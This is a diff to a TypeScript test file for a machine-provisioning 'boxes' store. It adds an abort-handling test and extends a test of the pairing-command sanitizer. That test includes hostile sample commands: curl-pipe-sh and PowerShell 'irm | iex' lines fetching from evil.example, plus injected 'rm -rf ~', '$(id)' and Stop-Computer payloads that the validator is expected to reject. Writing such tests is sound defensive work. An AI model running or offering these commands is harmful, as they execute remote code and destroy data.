@@ -39,20 +39,10 @@ import {
   sanitizeBoxesResponse
 } from "./validate.ts";
 import { box, change, kind, offers, provider } from "./fixtures.test-helpers.ts";
+import { deferred } from "../deferred.test-helpers.ts";
 
 const TOTALS = { activeCount: 1, hourlyUsd: 0.0119, monthEstimatedUsd: 3.1 };
 const listOf = (...boxes: ReturnType<typeof box>[]): BoxesResponse => ({ boxes, totals: TOTALS });
-
-/** A deferred answer: the test decides when (and with what) a read resolves. */
-function deferred<T>() {
-  let resolve!: (value: T) => void;
-  let reject!: (error: unknown) => void;
-  const promise = new Promise<T>((res, rej) => {
-    resolve = res;
-    reject = rej;
-  });
-  return { promise, resolve, reject };
-}
 
 function fakeApi(overrides: Partial<Record<keyof BoxesApi, unknown>> = {}, connection = "c1") {
   const calls: string[] = [];
@@ -383,8 +373,26 @@ describe("the boxes store", () => {
     assert.equal(await a, await b);
     assert.equal(calls.filter((call) => call.startsWith("offers:")).length, 1);
 
+    resetBoxes();
     const wrong = fakeApi({ getBoxOffers: async () => offers({ kind: "windows" }) });
-    await assert.rejects(loadBoxOffers(wrong.api, "hetzner", "linux", { fresh: true }), /unexpected shape/);
+    await assert.rejects(loadBoxOffers(wrong.api, "hetzner", "linux"), /unexpected shape/);
+  });
+
+  it("a caller that aborts leaves a shared offers read to the others", async () => {
+    const answer = deferred<unknown>();
+    const { api } = fakeApi({
+      getBoxOffers: (_id: string, _kind: string, signal?: AbortSignal) => {
+        signal?.addEventListener("abort", () => answer.reject(signal.reason));
+        return answer.promise;
+      }
+    });
+    const gone = new AbortController();
+    const first = loadBoxOffers(api, "hetzner", "linux", { signal: gone.signal });
+    gone.abort();
+    const second = loadBoxOffers(api, "hetzner", "linux");
+    await assert.rejects(first, { name: "AbortError" });
+    answer.resolve(offers());
+    assert.equal((await second).provider, "hetzner");
   });
 
   it("marks a Windows image as preparing at once", async () => {
@@ -569,15 +577,21 @@ describe("bring-your-own machine payloads", () => {
     assert.equal(sanitizeBoxSummary({ ...box(), deviceHost: "yes" })?.deviceHost, undefined);
   });
 
-  it("a pairing answer is kept only with a curl … | sh command to the pair route", () => {
+  it("a pairing answer is kept only with the curl or PowerShell command to the pair route", () => {
     const command = "curl -fsSL https://orq.example.com/api/boxes/pair/AbC_12-x | sh";
     const response = { box: machine, command, expiresAt: "2026-10-27T10:30:00.000Z" };
+    const windows = (url: string) => `powershell -NoProfile -ExecutionPolicy Bypass -Command "[Net.ServicePointManager]::SecurityProtocol = 'Tls12'; irm '${url}' | iex"`;
+    const windowsCommand = windows("https://orq.example.com/api/boxes/pair/AbC_12-x");
     assert.equal(sanitizeByoPairingResponse(response)?.command, command);
+    assert.equal(sanitizeByoPairingResponse({ ...response, command: windowsCommand })?.command, windowsCommand);
     for (const unsafe of [
       `${command}; rm -rf ~`,
       "curl -fsSL https://orq.example.com;id;/api/boxes/pair/AbC_12-x | sh",
       "curl -fsSL https://$(id)/api/boxes/pair/AbC_12-x | sh",
-      "curl -fsSL https://evil.example/x | sh"
+      "curl -fsSL https://evil.example/x | sh",
+      `${windowsCommand}; Stop-Computer`,
+      windows("https://orq.example.com/x';Stop-Computer;'/api/boxes/pair/AbC_12-x"),
+      windows("https://evil.example/x")
     ]) assert.equal(sanitizeByoPairingResponse({ ...response, command: unsafe }), null, unsafe);
     assert.equal(sanitizeByoPairingResponse({ ...response, box: null }), null);
     assert.equal(sanitizeByoPairingResponse({ box: machine, command }), null);
